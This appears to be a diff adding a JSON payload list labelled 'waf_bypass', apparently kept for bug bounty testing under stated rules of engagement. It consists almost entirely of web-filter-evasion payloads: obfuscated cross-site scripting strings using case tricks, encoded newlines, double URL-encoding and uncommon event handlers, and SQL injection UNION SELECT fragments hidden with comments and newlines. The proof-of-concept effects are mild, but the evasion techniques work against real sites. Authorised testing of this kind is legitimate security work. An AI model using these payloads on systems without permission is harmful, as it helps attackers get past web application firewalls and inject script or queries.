@@ -1,0 +1,17 @@
+{
+  "type": "waf_bypass",
+  "updated": "2026-11-02T00:57:59.499015",
+  "verified_source": "books",
+  "safe_payloads": [
+    "<svg%0aonload%0a=alert(document.domain)>",
+    "<ScRiPt>alert(document.domain)</ScRiPt>",
+    "%253Csvg%20onload%3Dalert(document.domain)%253E",
+    "<details open ontoggle=alert(document.domain)>",
+    "<sVg/onload=alert(document.domain)>",
+    "<marquee loop=1 behavior=slide width=0 onstart=alert(document.domain)>",
+    "/*comment*/ UNION SELECT",
+    "%0A UNION %0A SELECT 1,@@version,3--+",
+    "<svg%0Aonload%0A=alert(1)>"
+  ],
+  "note": "Safe PoC only: alert(document.domain), @@version, hostname, example.com, 2 test accounts, RoE X-HackerOne-Research radicalglitch IP REDACTED rate limit 1 req/sec Reference ID handling"
+}
